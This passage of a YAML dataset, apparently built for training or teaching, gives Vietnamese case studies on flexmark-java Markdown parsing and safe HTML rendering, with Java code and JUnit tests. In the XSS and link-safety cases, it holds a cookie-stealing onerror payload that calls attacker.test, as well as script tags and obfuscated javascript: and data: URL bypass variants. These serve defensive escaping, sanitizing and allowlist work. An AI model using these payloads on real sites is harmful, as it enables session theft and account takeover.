@@ -1,0 +1,2602 @@
+caseStudy:
+  - groupID: 1
+    groupName: "Phân tích CommonMark, cấu hình extension và ranh giới HTML an toàn"
+    cases:
+      - index: 0
+        situation: "Một nền tảng tài liệu Java lưu hướng dẫn triển khai bằng Markdown; nhóm dùng regex tìm dấu # để tạo mục lục nên các dòng comment và ví dụ code chứa dấu # cũng bị coi là heading. Đội phát triển cần đánh giá khả năng dùng flexmark-java phân tích CommonMark thành AST để phân biệt nội dung thật với văn bản ví dụ."
+        resolve: "Thay thế bộ lọc regex bằng `Parser.builder().build().parse(markdown)` của flexmark-java, sau đó dùng `NodeVisitor` với `VisitHandler<>(Heading.class, ...)` để chỉ thu thập các node `Heading` thực sự trong cây AST. Vì `FencedCodeBlock` và `IndentedCodeBlock` được parser tách thành node mã nguồn riêng biệt (không chứa `Heading` con), các dòng `# comment` bên trong khối code sẽ tự động bị loại khỏi mục lục mà không cần xử lý ngoại lệ thủ công."
+        knowledge: "Markdown có ngữ pháp nhạy ngữ cảnh khối (block-level vs inline-level), nên biểu thức chính quy theo từng dòng không thể phân biệt dấu `#` của ATX heading với `#` nằm trong khối code hoặc chuỗi văn bản. Trình phân tích tuân chuẩn CommonMark của flexmark-java xây dựng cây AST có cấu trúc node tường minh (`Heading`, `FencedCodeBlock`, `IndentedCodeBlock`), bảo đảm trích xuất cấu trúc tài liệu chính xác."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Biểu thức chính quy theo từng dòng (`^#{1,6}\s+(.+)$` với `Pattern.MULTILINE`) không giữ trạng thái ngữ cảnh khối (*block context*) của CommonMark, nên không phân biệt được dòng `#` nằm ngoài cùng với dòng `#` nằm trong `FencedCodeBlock` hoặc `IndentedCodeBlock`.
+          - **Phản ví dụ lỗi:** Với đoạn Markdown chứa khối lệnh bash:
+            ````markdown
+            # Hướng dẫn cài đặt
+            ```bash
+            # Bước 1: tạo file cấu hình
+            export PORT=8080
+            ```
+            ````
+            Bộ lọc regex sinh ra 2 mục lục (`"Hướng dẫn cài đặt"` và `"Bước 1: tạo file cấu hình"`), khiến mục lục bị ô nhiễm bởi các dòng comment trong ví dụ code.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`HeadingExtractor` AST Visitor + JUnit 5 Test)
+
+          ```java
+          // src/main/java/com/example/docs/MarkdownHeadingExtractor.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ast.Heading;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Node;
+          import com.vladsch.flexmark.util.ast.NodeVisitor;
+          import com.vladsch.flexmark.util.ast.VisitHandler;
+
+          import java.util.ArrayList;
+          import java.util.List;
+          import java.util.regex.Pattern;
+
+          public class MarkdownHeadingExtractor {
+
+              public record HeadingEntry(int level, String text) {}
+
+              private static final Pattern LEGACY_REGEX = Pattern.compile("^#{1,6}\\s+(.+)$", Pattern.MULTILINE);
+              private final Parser parser = Parser.builder().build();
+
+              // BEFORE: Regex theo dong bi nham comment '#' ben trong code block thanh heading
+              public List<String> extractLegacyWithRegex(String markdown) {
+                  var matcher = LEGACY_REGEX.matcher(markdown);
+                  List<String> titles = new ArrayList<>();
+                  while (matcher.find()) {
+                      titles.add(matcher.group(1).trim());
+                  }
+                  return titles;
+              }
+
+              // AFTER: Duyet AST bang NodeVisitor chi thu thap dung node Heading
+              public List<HeadingEntry> extractWithAst(String markdown) {
+                  Node document = parser.parse(markdown);
+                  List<HeadingEntry> headings = new ArrayList<>();
+                  NodeVisitor visitor = new NodeVisitor(
+                      new VisitHandler<>(Heading.class, heading ->
+                          headings.add(new HeadingEntry(heading.getLevel(), heading.getText().toString())))
+                  );
+                  visitor.visit(document);
+                  return List.copyOf(headings);
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/MarkdownHeadingExtractorTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import java.util.List;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class MarkdownHeadingExtractorTest {
+
+              private final MarkdownHeadingExtractor extractor = new MarkdownHeadingExtractor();
+
+              @Test
+              void shouldIgnoreHashCommentsInsideFencedAndIndentedCodeBlocks() {
+                  String md = "# Cài đặt\n\n"
+                          + "```bash\n"
+                          + "# Comment này không phải heading\n"
+                          + "echo ok\n"
+                          + "```\n\n"
+                          + "    # Indented code comment cũng không phải heading\n\n"
+                          + "## Kiểm thử\n";
+
+                  // Phan vi du Before: regex lay nham 4 dong!
+                  assertEquals(4, extractor.extractLegacyWithRegex(md).size());
+
+                  // After: AST chi thu thap dung 2 Heading thuc su
+                  List<MarkdownHeadingExtractor.HeadingEntry> actual = extractor.extractWithAst(md);
+                  assertEquals(List.of(
+                      new MarkdownHeadingExtractor.HeadingEntry(1, "Cài đặt"),
+                      new MarkdownHeadingExtractor.HeadingEntry(2, "Kiểm thử")
+                  ), actual);
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5 trong dự án Maven:**
+            ```bash
+            mvn test -Dtest=MarkdownHeadingExtractorTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử thêm **Setext heading** (dòng chữ gạch dưới bằng `===` hoặc `---`) vào tài liệu: xác nhận `Heading.class` vẫn bắt đúng `level = 1/2`, điều mà regex `#` không làm được.
+            2. Thử heading có chứa định dạng inline như `## Cấu hình [TLS](https://example.com)`: gọi `new TextCollectingVisitor().collectAndGetText(heading)` để trích xuất văn bản thuần sạch sẽ thay vì giữ ký tự `[` `]` của cú pháp Markdown.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Một ứng dụng quản lý kiến thức nhận bảng Markdown có tiêu đề và ba cột, nhưng parser flexmark được cấu hình theo CommonMark cơ bản nên bảng hiển thị thành những đoạn văn với ký tự dấu gạch đứng. Người học cần xác định vai trò của extension bảng và điều kiện để Parser, HTML Renderer và Formatter hiểu cùng cấu trúc."
+        resolve: "Thêm dependency `flexmark-ext-tables` và đăng ký `TablesExtension.create()` vào một `MutableDataSet` dùng chung (`options.set(Parser.EXTENSIONS, List.of(TablesExtension.create()))`), rồi truyền cùng `DataHolder` đó vào cả `Parser.builder(options)`, `HtmlRenderer.builder(options)` và `Formatter.builder(options)`. Nếu thiếu extension ở bất kỳ thành phần nào, parser sẽ tạo `Paragraph` thay vì `TableBlock`, hoặc renderer/formatter sẽ không biết kết xuất node bảng."
+        knowledge: "Bảng theo cú pháp GFM (pipe tables) không thuộc chuẩn CommonMark lõi mà được cung cấp qua `TablesExtension` trong flexmark-java. Một extension cần được chia sẻ đồng bộ qua `MutableDataSet`/`DataHolder` giữa Parser (tạo node AST mở rộng), HtmlRenderer (render `<table>`, `<thead>`, `<tbody>`) và Formatter (căn chỉnh cột bảng) để bảo đảm tính nhất quán đầu-cuối."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Pipe table (`| A | B | C |`) thuộc GFM chứ không thuộc chuẩn CommonMark lõi. Khi dùng `Parser.builder().build()` không có `TablesExtension`, flexmark phân tích các dòng bảng thành `Paragraph` chứa chuỗi văn bản thuần có ký tự `|`.
+          - **Phản ví dụ lỗi:** Ngay cả khi bật `TablesExtension` ở `Parser` mà quên truyền cùng `DataHolder` vào `HtmlRenderer.builder(options)` hoặc `Formatter.builder(options)`, renderer/formatter thiếu `TableNodeRenderer` tương ứng nên không thể xuất `<table>` hay căn chỉnh cột bảng.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`pom.xml` + Shared `DataHolder` Pipeline + JUnit 5 Test)
+
+          ```xml
+          <!-- pom.xml dependency cho bang GFM trong flexmark-java -->
+          <dependency>
+            <groupId>com.vladsch.flexmark</groupId>
+            <artifactId>flexmark-ext-tables</artifactId>
+            <version>0.64.8</version>
+          </dependency>
+          ```
+
+          ```java
+          // src/main/java/com/example/docs/MarkdownTablePipeline.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ext.tables.TablesExtension;
+          import com.vladsch.flexmark.formatter.Formatter;
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Document;
+          import com.vladsch.flexmark.util.data.DataHolder;
+          import com.vladsch.flexmark.util.data.MutableDataSet;
+
+          import java.util.List;
+
+          public class MarkdownTablePipeline {
+
+              private final DataHolder sharedOptions;
+              private final Parser parser;
+              private final HtmlRenderer renderer;
+              private final Formatter formatter;
+
+              public MarkdownTablePipeline() {
+                  // Dung chung mot DataHolder duy nhat cho Parser, HtmlRenderer va Formatter
+                  this.sharedOptions = new MutableDataSet()
+                      .set(Parser.EXTENSIONS, List.of(TablesExtension.create()))
+                      .set(TablesExtension.COLUMN_SPANS, false)
+                      .set(TablesExtension.HEADER_SEPARATOR_COLUMN_MATCH, true);
+
+                  this.parser = Parser.builder(sharedOptions).build();
+                  this.renderer = HtmlRenderer.builder(sharedOptions).build();
+                  this.formatter = Formatter.builder(sharedOptions).build();
+              }
+
+              public String toHtml(String markdown) {
+                  Document doc = parser.parse(markdown);
+                  return renderer.render(doc);
+              }
+
+              public String formatMarkdown(String markdown) {
+                  Document doc = parser.parse(markdown);
+                  return formatter.render(doc);
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/MarkdownTablePipelineTest.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import org.junit.jupiter.api.Test;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class MarkdownTablePipelineTest {
+
+              @Test
+              void shouldRenderAndFormatThreeColumnTableConsistently() {
+                  String tableMd = "| Dịch vụ | Cổng | Trạng thái |\n"
+                                 + "|---|---|---|\n"
+                                 + "| billing | 8081 | UP |\n";
+
+                  // Before: CommonMark co ban xuat ra <p> voi dau '|'
+                  String brokenHtml = HtmlRenderer.builder().build().render(Parser.builder().build().parse(tableMd));
+                  assertFalse(brokenHtml.contains("<table>"));
+                  assertTrue(brokenHtml.contains("<p>| Dịch vụ"));
+
+                  // After: Dung chung DataHolder voi TablesExtension
+                  MarkdownTablePipeline pipeline = new MarkdownTablePipeline();
+                  String html = pipeline.toHtml(tableMd);
+                  assertTrue(html.contains("<table>") && html.contains("<thead>") && html.contains("<td>billing</td>"));
+
+                  String formatted = pipeline.formatMarkdown(tableMd);
+                  assertTrue(formatted.contains("| Dịch vụ | Cổng | Trạng thái |"));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=MarkdownTablePipelineTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử bảng có dòng thiếu cột hoặc số cột không khớp header (`HEADER_SEPARATOR_COLUMN_MATCH = true` vs `false`): quan sát cách bảng không hợp lệ rơi về `Paragraph` khi bật strict match.
+            2. Thử căn lề cột bằng dấu hai chấm (`|:---|---:|`) và xác nhận HTML sinh ra giữ đúng `align="left"` / `align="right"`.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Một wiki hỗ trợ danh sách công việc với dấu chọn trong Markdown, nhưng sau khi cập nhật trình kết xuất, các ô chọn biến mất và mọi mục đều trở thành danh sách thông thường. Nhóm cần đánh giá những extension nào đang được bật và cách bảo toàn ý nghĩa của tài liệu qua các bước parse và render."
+        resolve: "Kiểm tra lại cấu hình `Parser.EXTENSIONS` ở trình kết xuất mới để bảo đảm `TaskListExtension.create()` (từ `flexmark-ext-gfm-tasklist`) đã được bật đồng bộ với phía parser. Khi kiểm thử nâng cấp, xác minh cả AST (kiểm tra sự tồn tại của `TaskListItem` với thuộc tính `isItemDoneMarker()`) lẫn HTML đầu ra (`<input type=\"checkbox\" ...>`) và thiết lập cấu hình `DataHolder` tập trung dùng chung cho toàn pipeline."
+        knowledge: "Danh sách công việc `- [ ]` và `- [x]` là phần mở rộng GFM được xử lý bởi `TaskListExtension` thông qua node `TaskListItem` kế thừa hành vi mục danh sách. Nếu chỉ bật extension ở bước phân tích hoặc bỏ quên ở bản cập nhật `HtmlRenderer`, các node đặc thù không có `NodeRenderer` tương ứng sẽ rơi về cách kết xuất danh sách thường hoặc mất trạng thái hoàn thành."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Sau đợt nâng cấp, trình kết xuất (`HtmlRenderer`) được khởi tạo lại bằng cấu hình mới nhưng quên thêm `TaskListExtension.create()` vào `Parser.EXTENSIONS` (hoặc phía parser bị cấu hình thiếu).
+          - **Phản ví dụ lỗi:** Với đoạn `- [x] Đã sao lưu DB`, nếu thiếu `TaskListExtension` ở parser, node sinh ra chỉ là `BulletListItem` với văn bản literal `"[x] Đã sao lưu DB"`; nếu chỉ thiếu ở renderer mới, `TaskListItem` không có `TaskListNodeRenderer` chuyên biệt nên bị kết xuất thành `<li>` thường và mất hoàn toàn `<input type="checkbox" ...>` cùng thuộc tính `checked`.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`TaskListExtension` Unified Config + AST & HTML Test)
+
+          ```java
+          // src/main/java/com/example/docs/WikiMarkdownConfiguration.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ext.gfm.tasklist.TaskListExtension;
+          import com.vladsch.flexmark.ext.tables.TablesExtension;
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.data.DataHolder;
+          import com.vladsch.flexmark.util.data.MutableDataSet;
+          import org.springframework.context.annotation.Bean;
+          import org.springframework.context.annotation.Configuration;
+
+          import java.util.List;
+
+          @Configuration
+          public class WikiMarkdownConfiguration {
+
+              @Bean
+              public DataHolder wikiMarkdownOptions() {
+                  return new MutableDataSet()
+                      .set(Parser.EXTENSIONS, List.of(
+                          TaskListExtension.create(),
+                          TablesExtension.create()
+                      ));
+              }
+
+              @Bean
+              public Parser markdownParser(DataHolder wikiMarkdownOptions) {
+                  return Parser.builder(wikiMarkdownOptions).build();
+              }
+
+              @Bean
+              public HtmlRenderer markdownHtmlRenderer(DataHolder wikiMarkdownOptions) {
+                  return HtmlRenderer.builder(wikiMarkdownOptions).build();
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/TaskListPreservationTest.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.ext.gfm.tasklist.TaskListExtension;
+          import com.vladsch.flexmark.ext.gfm.tasklist.TaskListItem;
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Node;
+          import com.vladsch.flexmark.util.ast.NodeVisitor;
+          import com.vladsch.flexmark.util.ast.VisitHandler;
+          import org.junit.jupiter.api.Test;
+
+          import java.util.ArrayList;
+          import java.util.List;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class TaskListPreservationTest {
+
+              @Test
+              void shouldPreserveTaskListAstAndCheckboxHtml() {
+                  var config = new WikiMarkdownConfiguration();
+                  var opts = config.wikiMarkdownOptions();
+                  Parser parser = config.markdownParser(opts);
+                  HtmlRenderer renderer = config.markdownHtmlRenderer(opts);
+
+                  String md = "- [ ] Viết unit test\n- [x] Chạy kiểm thử tích hợp\n";
+                  Node doc = parser.parse(md);
+
+                  // 1. Kiem tra AST co TaskListItem va trang thai done chinh xac
+                  List<Boolean> doneStates = new ArrayList<>();
+                  new NodeVisitor(new VisitHandler<>(TaskListItem.class, item -> doneStates.add(item.isItemDoneMarker())))
+                      .visit(doc);
+                  assertEquals(List.of(false, true), doneStates);
+
+                  // 2. Kiem tra HTML co checkbox
+                  String html = renderer.render(doc);
+                  assertTrue(html.contains("type=\"checkbox\""));
+                  assertTrue(html.contains("checked=\"checked\""));
+
+                  // 3. Phan vi du: renderer thieu TaskListExtension mat checkbox
+                  String brokenHtml = HtmlRenderer.builder().build().render(doc);
+                  assertFalse(brokenHtml.contains("type=\"checkbox\""));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=TaskListPreservationTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử thêm mục danh sách có chữ hoa `- [X] Hoàn thành` và mục đánh số `1. [x] Bước một`: xác nhận `TaskListExtension` xử lý đúng cả `- [X]` và ordered task list.
+            2. Đưa bộ test `TaskListPreservationTest` vào bài kiểm tra hồi quy bắt buộc trước khi chấp nhận bất kỳ PR nâng cấp phiên bản `flexmark-*` hoặc tái cấu trúc `HtmlRenderer`.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Một hệ thống nhận Markdown từ người dùng bên ngoài rồi kết xuất thành HTML trong trang quản trị; nội dung có thẻ HTML gắn handler sự kiện được chuyển nguyên sang trang và chạy trong trình duyệt. Đội kỹ thuật cần phân tích ranh giới tin cậy, tùy chọn xử lý HTML thô và nhu cầu kiểm soát HTML đầu ra an toàn."
+        resolve: "Với đầu vào từ người dùng không tin cậy, bật `HtmlRenderer.ESCAPE_HTML` (hoặc `HtmlRenderer.SUPPRESS_HTML`) trong `MutableDataSet` để ngăn flexmark chuyển thẳng `HtmlBlock`/`HtmlInline` sang trình duyệt, đồng thời truyền HTML đầu ra qua bộ lọc HTML sanitizer theo allowlist (như OWASP Java HTML Sanitizer hoặc Jsoup `Safelist`) trước khi hiển thị trong trang quản trị. Ghi rõ ranh giới tin cậy: không bao giờ tin tưởng cờ cấu hình parse đơn lẻ làm lớp bảo vệ XSS duy nhất."
+        knowledge: "Theo chuẩn CommonMark, HTML thô nhúng trong Markdown là cú pháp hợp lệ và mặc định `HtmlRenderer` giữ nguyên thẻ HTML thô trong kết quả đầu ra. Khi dữ liệu đến từ nguồn bên ngoài, việc kết hợp tùy chọn escape/suppress HTML của flexmark với bước sanitize theo allowlist (loại bỏ thuộc tính `on*`, `<script>`, `<iframe>`) là bắt buộc để chặn lỗ hổng XSS."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** `HtmlRenderer` mặc định của flexmark giữ `ESCAPE_HTML = false` và `SUPPRESS_HTML = false` để tuân thủ chuẩn CommonMark (cho phép nhúng HTML thô). Khi hệ thống nhận Markdown từ người dùng ngoài mà render thẳng lên trang quản trị, các node `HtmlBlock`/`HtmlInline` được xuất nguyên văn ra DOM.
+          - **Phản ví dụ lỗi:** Người dùng gửi nội dung chứa `<img src=x onerror="fetch('https://attacker.test?c='+document.cookie)">` hoặc `<svg onload="alert(1)">`. Trong `HtmlRenderer` mặc định, thẻ HTML độc hại này được giữ nguyên trong kết quả và thực thi JavaScript ngay trong phiên trình duyệt của quản trị viên (Stored XSS).
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`SafeAdminMarkdownService` + Jsoup Safelist + JUnit 5 XSS Test)
+
+          ```java
+          // src/main/java/com/example/docs/SafeAdminMarkdownService.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import com.vladsch.flexmark.util.ast.Node;
+          import com.vladsch.flexmark.util.data.MutableDataSet;
+          import org.jsoup.Jsoup;
+          import org.jsoup.safety.Safelist;
+          import org.springframework.stereotype.Service;
+
+          @Service
+          public class SafeAdminMarkdownService {
+
+              private final Parser parser;
+              private final HtmlRenderer unsafeLegacyRenderer;
+              private final HtmlRenderer hardenedRenderer;
+              private final Safelist strictSafelist;
+
+              public SafeAdminMarkdownService() {
+                  this.parser = Parser.builder().build();
+                  // BEFORE (Nguy hiem): Mac dinh giu nguyen HTML tho -> XSS!
+                  this.unsafeLegacyRenderer = HtmlRenderer.builder().build();
+
+                  // AFTER (Defense-in-Depth):
+                  // Lop 1: Escape toan bo HTML tho nhung trong Markdown
+                  MutableDataSet safeOptions = new MutableDataSet()
+                      .set(HtmlRenderer.ESCAPE_HTML, true);
+                  this.hardenedRenderer = HtmlRenderer.builder(safeOptions).build();
+
+                  // Lop 2: Allowlist HTML Sanitizer (chi giu the an toan, loai bo on*, script, javascript:)
+                  this.strictSafelist = Safelist.relaxed()
+                      .removeTags("img") // tuy chon neu khong cho phep anh ngoai, hoac giu voi protocol https
+                      .addProtocols("a", "href", "https", "http", "mailto");
+              }
+
+              public String renderUnsafeForDemo(String untrustedMd) {
+                  return unsafeLegacyRenderer.render(parser.parse(untrustedMd));
+              }
+
+              public String renderSafeHtml(String untrustedMd) {
+                  Node document = parser.parse(untrustedMd);
+                  String rendered = hardenedRenderer.render(document);
+                  return Jsoup.clean(rendered, strictSafelist);
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/SafeAdminMarkdownServiceTest.java
+          package com.example.docs;
+
+          import org.junit.jupiter.api.Test;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class SafeAdminMarkdownServiceTest {
+
+              private final SafeAdminMarkdownService service = new SafeAdminMarkdownService();
+
+              @Test
+              void shouldNeutralizeEventHandlerXssInUntrustedMarkdown() {
+                  String xssPayload = "Xin chào <img src=x onerror=\"alert(1)\"> và <script>steal()</script>";
+
+                  // Before: giu nguyen onerror va <script> -> XSS!
+                  String unsafeHtml = service.renderUnsafeForDemo(xssPayload);
+                  assertTrue(unsafeHtml.contains("onerror=") && unsafeHtml.contains("<script>"));
+
+                  // After: Escape + Allowlist Sanitizer loai bo hoan toan ma doc nhung giu van ban hop le
+                  String safeHtml = service.renderSafeHtml(xssPayload);
+                  assertFalse(safeHtml.contains("onerror="));
+                  assertFalse(safeHtml.contains("<script>"));
+                  assertTrue(safeHtml.contains("Xin chào"));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5 (cần `org.jsoup:jsoup` trên classpath Maven):**
+            ```bash
+            mvn test -Dtest=SafeAdminMarkdownServiceTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử phân biệt khi nào chọn `HtmlRenderer.ESCAPE_HTML = true` (hiển thị nguyên văn thẻ như ví dụ chữ) vs `HtmlRenderer.SUPPRESS_HTML = true` (xóa bỏ thẻ HTML thô hoàn toàn khỏi đầu ra).
+            2. Kiểm tra thêm biến thể `<a href="javascript:alert(1)">Bấm</a>` qua `Safelist` để bảo đảm cả hai lớp (cấu hình flexmark + Jsoup allowlist) đều chặn tuyệt đối giao thức nguy hiểm.
+        readmeRelated:
+          anchorList: []
+  - groupID: 2
+    groupName: "An toàn liên kết, khối code và duyệt biến đổi cây AST"
+    cases:
+      - index: 0
+        situation: "Một bài viết Markdown chứa liên kết có địa chỉ bắt đầu bằng một giao thức không được phép; khi chuyển thành HTML, liên kết trở thành điểm kích hoạt hành vi nguy hiểm khi nhân viên nhấp vào. Người học cần đánh giá chính sách URL của hệ thống và giới hạn của việc chỉ parse đúng cú pháp Markdown mà không xác thực nội dung liên kết."
+        resolve: "Cài đặt `LinkResolverFactory` / `AttributeProvider` tùy biến trong `HtmlRenderer` (hoặc kiểm tra URL tại tầng AST visitor) để chỉ cho phép các giao thức trong allowlist (`https`, `http`, `mailto`, đường dẫn tương đối an toàn) và vô hiệu hóa hoặc loại bỏ các URL dùng `javascript:`, `data:`, `vbscript:`. Đồng thời áp dụng HTML sanitizer cho toàn bộ đầu ra HTML và bổ sung unit test với biến thể mã hóa phần trăm hoặc khoảng trắng trong URL."
+        knowledge: "CommonMark và flexmark-java chỉ kiểm tra cấu trúc cú pháp của liên kết `[text](url)`, không mặc định chặn các scheme nguy hiểm như `javascript:` trong `href`. Nếu bỏ qua bước kiểm chứng giao thức theo allowlist ở `LinkResolver`, `AttributeProvider` hoặc HTML sanitizer, kẻ tấn công có thể chèn payload thực thi mã ngay trong liên kết Markdown hợp lệ."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** `Parser` của flexmark-java chỉ kiểm tra cú pháp `[text](url)`, không kiểm duyệt giao thức (*URL scheme*). Mặc định `HtmlRenderer` xuất nguyên vẹn `<a href="javascript:alert(document.domain)">` hoặc `<a href="data:text/html,...">`.
+          - **Phản ví dụ lỗi:** Kẻ tấn công gửi link ẩn sau chữ bình thường `[Xem chi tiết hóa đơn](&#x6a;avascript:fetch(...))` hoặc `[Tải báo cáo](  JavaScript:alert(1))`. Khi nhân viên quản trị bấm vào, mã độc thực thi trực tiếp dưới quyền quản trị.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (`AllowlistLinkResolver` + JUnit 5 Scheme Bypass Test)
+
+          ```java
+          // src/main/java/com/example/docs/SafeUrlLinkResolver.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.html.LinkResolver;
+          import com.vladsch.flexmark.html.LinkResolverFactory;
+          import com.vladsch.flexmark.html.renderer.LinkResolverBasicContext;
+          import com.vladsch.flexmark.html.renderer.LinkStatus;
+          import com.vladsch.flexmark.html.renderer.ResolvedLink;
+          import com.vladsch.flexmark.util.ast.Node;
+          import org.jetbrains.annotations.NotNull;
+          import org.jetbrains.annotations.Nullable;
+
+          import java.net.URI;
+          import java.util.Locale;
+          import java.util.Set;
+
+          public class SafeUrlLinkResolver implements LinkResolver {
+
+              private static final Set<String> ALLOWED_SCHEMES = Set.of("http", "https", "mailto");
+
+              @Override
+              public @NotNull ResolvedLink resolveLink(@NotNull Node node,
+                                                       @NotNull LinkResolverBasicContext context,
+                                                       @NotNull ResolvedLink link) {
+                  String rawUrl = link.getUrl();
+                  if (isAllowedUrl(rawUrl)) {
+                      return link.withStatus(LinkStatus.VALID);
+                  }
+                  // Vo hieu hoa lien ket khong an toan (khong giu href doc hai!)
+                  return link.withStatus(LinkStatus.INVALID).withUrl("#blocked-unsafe-url");
+              }
+
+              public static boolean isAllowedUrl(String rawUrl) {
+                  if (rawUrl == null) return false;
+                  // Loai bo ky tu dieu khien/khoang trang an truoc khi kiem tra scheme
+                  String cleaned = rawUrl.replaceAll("[\\p{Cntrl}\\s]+", "");
+                  if (cleaned.isEmpty() || cleaned.startsWith("#") || (cleaned.startsWith("/") && !cleaned.startsWith("//"))) {
+                      return true; // Anchor noi bo hoac relative path an toan (chan protocol-relative '//evil.com')
+                  }
+                  try {
+                      URI uri = URI.create(cleaned);
+                      String scheme = uri.getScheme();
+                      if (scheme == null) {
+                          return !cleaned.contains(":"); // Relative path khong chua ':' (tranh jav&#x09;ascript:)
+                      }
+                      return ALLOWED_SCHEMES.contains(scheme.toLowerCase(Locale.ROOT));
+                  } catch (IllegalArgumentException ex) {
+                      return false;
+                  }
+              }
+
+              public static class Factory implements LinkResolverFactory {
+                  @Override public @Nullable Set<Class<?>> getAfterDependents() { return null; }
+                  @Override public @Nullable Set<Class<?>> getBeforeDependents() { return null; }
+                  @Override public boolean affectsGlobalScope() { return false; }
+                  @Override public @NotNull LinkResolver apply(@NotNull LinkResolverBasicContext context) {
+                      return new SafeUrlLinkResolver();
+                  }
+              }
+          }
+          ```
+
+          ```java
+          // src/test/java/com/example/docs/SafeUrlLinkResolverTest.java
+          package com.example.docs;
+
+          import com.vladsch.flexmark.html.HtmlRenderer;
+          import com.vladsch.flexmark.parser.Parser;
+          import org.junit.jupiter.api.Test;
+          import static org.junit.jupiter.api.Assertions.*;
+
+          class SafeUrlLinkResolverTest {
+
+              @Test
+              void shouldBlockDangerousUrlSchemesAndAllowSafeOnes() {
+                  Parser parser = Parser.builder().build();
+                  HtmlRenderer safeRenderer = HtmlRenderer.builder()
+                      .linkResolverFactory(new SafeUrlLinkResolver.Factory())
+                      .build();
+
+                  String md = "[Doc](https://docs.internal/a) "
+                            + "[Bad1](javascript:alert(1)) "
+                            + "[Bad2](  JaVaScRiPt:alert(2)) "
+                            + "[Bad3](data:text/html,<script>alert(3)</script>)";
+
+                  String html = safeRenderer.render(parser.parse(md));
+                  assertTrue(html.contains("href=\"https://docs.internal/a\""));
+                  assertFalse(html.toLowerCase().contains("javascript:"));
+                  assertFalse(html.toLowerCase().contains("data:text/html"));
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm thử JUnit 5:**
+            ```bash
+            mvn test -Dtest=SafeUrlLinkResolverTest
+            ```
+          - **Case biên thực hành:**
+            1. Thử thêm các biến thể bypass phổ biến: entity trong URL (`[X](javascript&#58;alert(1))`), ký tự tab giữa chữ (`[X](java&#x09;script:alert(1))`), và protocol-relative URL (`[X](//evil.example/phish)`): xác nhận kết hợp `SafeUrlLinkResolver` + HTML sanitizer (như Jsoup `Safelist`) chặn triệt để 100%.
+            2. Với hệ thống chỉ chấp nhận liên kết nội bộ, bổ sung thêm `AttributeProvider` gắn `rel="noopener noreferrer nofollow"` và `target="_blank"` cho các URL ngoài domain công ty.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Một nhóm định xuất Markdown thành HTML nhưng muốn giữ nguyên ký tự <, > và & trong khối code; renderer đang xử lý phần code như HTML bình thường nên ví dụ cú pháp bị biến dạng hoặc mất đoạn. Đội phát triển cần xác định ranh giới giữa code block, code span và nội dung được diễn giải thành markup."
+        resolve: "Kiểm tra pipeline để bảo đảm khối code được bọc đúng cú pháp Markdown (`FencedCodeBlock` với ba dấu backtick hoặc `IndentedCodeBlock` thụt 4 khoảng trắng, hoặc backtick đơn cho `Code` inline) trước khi qua `Parser` và sử dụng `HtmlRenderer` chuẩn của flexmark-java (không tắt cơ chế escape ký tự đặc biệt và không hậu xử lý bằng bước giải mã HTML thừa trên chuỗi đầu ra). Kiểm tra thêm xem dữ liệu trước khi vào parser có bị tiền xử lý biến đoạn code thành `HtmlBlock` hay không."
